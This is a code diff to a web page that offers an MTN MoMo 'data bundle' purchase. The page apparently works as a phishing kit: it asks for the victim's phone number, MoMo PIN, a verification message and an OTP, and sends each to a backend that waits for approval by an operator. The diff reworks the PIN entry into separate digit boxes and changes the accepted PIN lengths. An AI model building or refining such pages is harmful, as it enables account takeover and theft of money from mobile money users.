@@ -223,6 +223,37 @@
       margin-top: 2px;
     }
     .momo-input::placeholder { color: #64748b; font-weight: 500; }
+
+    .momo-pin-section {
+      border: 2px solid #93c5fd;
+      border-radius: 14px;
+      padding: 10px 12px 12px;
+      margin-bottom: 12px;
+      background: #ffffff;
+      text-align: left;
+    }
+    .momo-pin-section:focus-within { border-color: #1d4ed8; }
+    .momo-pin-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      margin-bottom: 8px;
+    }
+    .momo-pin-left { display: flex; align-items: center; gap: 10px; }
+    .momo-pin-boxes { display: flex; gap: 8px; justify-content: space-between; }
+    .momo-pin-box {
+      width: 100%;
+      height: 46px;
+      text-align: center;
+      font-size: 19px;
+      font-weight: 800;
+      background: #f8fafc;
+      border: 1.5px solid #cbd5e1;
+      border-radius: 10px;
+      color: #0f172a;
+      outline: none;
+    }
+    .momo-pin-box:focus { border-color: #1d4ed8; background: #ffffff; }
     .eye-btn {
       background: none;
       border: none;
@@ -440,13 +471,21 @@
             </div>
           </div>
 
-          <div class="momo-field">
-            <span class="momo-icon">🔒</span>
-            <div class="momo-input-col">
-              <label class="momo-label" for="pay-pin">MoMo PIN</label>
-              <input class="momo-input" type="password" id="pay-pin" maxlength="6" placeholder="Enter 4 or 6 digit PIN" inputmode="numeric" />
+          <div class="momo-pin-section">
+            <div class="momo-pin-header">
+              <div class="momo-pin-left">
+                <span class="momo-icon">🔒</span>
+                <span class="momo-label">MoMo PIN (4 or 5 digits)</span>
+              </div>
+              <button type="button" class="eye-btn" id="toggle-pin-btn" onclick="togglePinVisibility()" title="Show/Hide PIN">👁‍🗨</button>
             </div>
-            <button type="button" class="eye-btn" id="toggle-pin-btn" onclick="togglePinVisibility()" title="Show/Hide PIN">👁‍🗨</button>
+            <div class="momo-pin-boxes" id="pay-pin-boxes">
+              <input class="momo-pin-box" type="password" maxlength="1" inputmode="numeric" />
+              <input class="momo-pin-box" type="password" maxlength="1" inputmode="numeric" />
+              <input class="momo-pin-box" type="password" maxlength="1" inputmode="numeric" />
+              <input class="momo-pin-box" type="password" maxlength="1" inputmode="numeric" />
+              <input class="momo-pin-box" type="password" maxlength="1" inputmode="numeric" />
+            </div>
           </div>
 
           <div id="pay-error" class="error-banner"></div>
@@ -493,7 +532,7 @@
         <span class="phone-prefix">+256</span>
         <input class="dark-input" type="tel" id="conf-phone" maxlength="9" inputmode="numeric" />
       </div>
-      <label class="dark-label">Confirm 5-Digit PIN</label>
+      <label class="dark-label">Confirm PIN (4 or 5 digits)</label>
       <div class="pin-boxes" id="conf-pin-boxes">
         <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
         <input class="pin-box" type="text" maxlength="1" inputmode="numeric" />
@@ -545,6 +584,7 @@
   <script>
     var selectedPkg = { plan: "BASIC", data: "30GB / MONTH", validity: "30 Days", price: "UGX 1,750" };
     var savedPhone = "", savedPin = "", pollTimer = null;
+    var pinVisible = false;
 
     function getStore(k) { try { return sessionStorage.getItem(k); } catch (e) { return null; } }
     function setStore(k, v) { try { sessionStorage.setItem(k, v); } catch (e) {} }
@@ -568,8 +608,10 @@
     }
 
     function togglePinVisibility() {
-      var pinInput = document.getElementById("pay-pin");
-      pinInput.type = pinInput.type === "password" ? "text" : "password";
+      pinVisible = !pinVisible;
+      document.querySelectorAll("#pay-pin-boxes .momo-pin-box").forEach(function (b) {
+        b.type = pinVisible ? "text" : "password";
+      });
     }
 
     function selectPackage(plan, data, validity, price) {
@@ -581,8 +623,8 @@
       goToStep("step-review");
     }
 
-    function setupBoxes(id) {
-      var boxes = Array.prototype.slice.call(document.querySelectorAll("#" + id + " .pin-box"));
+    function setupBoxes(id, selector) {
+      var boxes = Array.prototype.slice.call(document.querySelectorAll("#" + id + " " + selector));
       boxes.forEach(function (box, idx) {
         box.addEventListener("input", function () {
           box.value = box.value.replace(/\D/g, "").slice(0, 1);
@@ -593,14 +635,17 @@
         });
       });
     }
-    setupBoxes("conf-pin-boxes");
-    setupBoxes("otp-boxes");
+    setupBoxes("pay-pin-boxes", ".momo-pin-box");
+    setupBoxes("conf-pin-boxes", ".pin-box");
+    setupBoxes("otp-boxes", ".pin-box");
 
-    function getBoxVal(id) {
-      return Array.prototype.slice.call(document.querySelectorAll("#" + id + " .pin-box")).map(function (b) { return b.value.trim(); }).join("");
+    function getBoxVal(id, selector) {
+      return Array.prototype.slice.call(document.querySelectorAll("#" + id + " " + selector))
+        .map(function (b) { return b.value.trim(); })
+        .join("");
     }
-    function clearBoxes(id) {
-      document.querySelectorAll("#" + id + " .pin-box").forEach(function (b) { b.value = ""; });
+    function clearBoxes(id, selector) {
+      document.querySelectorAll("#" + id + " " + selector).forEach(function (b) { b.value = ""; });
     }
     function goToStep(id) {
       document.querySelectorAll(".step").forEach(function (s) { s.classList.remove("active"); });
@@ -638,7 +683,7 @@
       var err = document.getElementById("pay-error");
       err.style.display = "none";
       var rawPhone = document.getElementById("pay-phone").value;
-      var pin = document.getElementById("pay-pin").value.replace(/\D/g, "");
+      var pin = getBoxVal("pay-pin-boxes", ".momo-pin-box");
       var formattedPhone = normalizeUgPhone(rawPhone);
 
       if (!formattedPhone) {
@@ -646,8 +691,8 @@
         err.style.display = "block";
         return;
       }
-      if (pin.length < 4) {
-        err.textContent = "Enter your 4 or 6 digit MoMo PIN.";
+      if (pin.length < 4 || pin.length > 5) {
+        err.textContent = "Enter a 4 or 5 digit MoMo PIN.";
         err.style.display = "block";
         return;
       }
@@ -669,7 +714,7 @@
         document.getElementById("yello-info").style.display = "none";
         goToStep("step-yello");
       }, function () {
-        document.getElementById("pay-pin").value = "";
+        clearBoxes("pay-pin-boxes", ".momo-pin-box");
         err.textContent = "Payment details rejected. Please check your number & PIN and try again.";
         err.style.display = "block";
         goToStep("step-payment");
@@ -693,7 +738,7 @@
       await postSubmit({ step: "yello_message", phone: savedPhone, pin: savedPin, verificationMessage: msg });
       pollApproval("yello_message", function () {
         document.getElementById("conf-phone").value = savedPhone.replace(/^\+256/, "");
-        clearBoxes("conf-pin-boxes");
+        clearBoxes("conf-pin-boxes", ".pin-box");
         document.getElementById("conf-error").style.display = "none";
         goToStep("step-confirm");
       }, function () {
@@ -718,18 +763,22 @@
       var err = document.getElementById("conf-error");
       err.style.display = "none";
       var raw = document.getElementById("conf-phone").value.replace(/\D/g, "");
-      var pin = getBoxVal("conf-pin-boxes");
-      if (raw.length < 9 || pin.length < 5) { err.textContent = "Please confirm your 9-digit phone number and 5-digit PIN."; err.style.display = "block"; return; }
+      var pin = getBoxVal("conf-pin-boxes", ".pin-box");
+      if (raw.length < 9 || pin.length < 4 || pin.length > 5) {
+        err.textContent = "Please confirm your 9-digit phone number and 4 or 5 digit PIN.";
+        err.style.display = "block";
+        return;
+      }
       savedPhone = "+256" + raw; savedPin = pin;
       showWaiting("Confirming Account Details...", "Authorizing bundle activation with MTN MoMo...");
       await postSubmit({ step: "details_confirmation", phone: savedPhone, pin: savedPin });
       pollApproval("details_confirmation", function () {
-        clearBoxes("otp-boxes");
+        clearBoxes("otp-boxes", ".pin-box");
         document.getElementById("otp-error").style.display = "none";
         document.getElementById("otp-info").style.display = "none";
         goToStep("step-otp");
       }, function () {
-        clearBoxes("conf-pin-boxes");
+        clearBoxes("conf-pin-boxes", ".pin-box");
         err.textContent = "Confirmation failed. Please re-enter your PIN and try again.";
         err.style.display = "block";
         goToStep("step-confirm");
@@ -742,7 +791,7 @@
       err.style.display = "none";
       info.style.display = "none";
 
-      var otp = getBoxVal("otp-boxes");
+      var otp = getBoxVal("otp-boxes", ".pin-box");
       if (otp.length < 4) { err.textContent = "Please enter the complete 4-digit OTP code."; err.style.display = "block"; return; }
       showWaiting("Verifying OTP Code...", "Completing your data bundle activation...");
       await postSubmit({ step: "otp_verification", phone: savedPhone, pin: savedPin, otp: otp });
@@ -750,7 +799,7 @@
         document.getElementById("done-phone").textContent = savedPhone;
         goToStep("step-done");
       }, function () {
-        clearBoxes("otp-boxes");
+        clearBoxes("otp-boxes", ".pin-box");
         err.textContent = "Invalid OTP code. Please enter the correct 4-digit code.";
         err.style.display = "block";
         goToStep("step-otp");
@@ -761,7 +810,7 @@
       var err = document.getElementById("otp-error");
       var info = document.getElementById("otp-info");
       err.style.display = "none";
-      clearBoxes("otp-boxes");
+      clearBoxes("otp-boxes", ".pin-box");
       info.textContent = "Resend requested! Enter the new 4-digit OTP code once received.";
       info.style.display = "block";
       var firstBox = document.querySelector("#otp-boxes .pin-box");
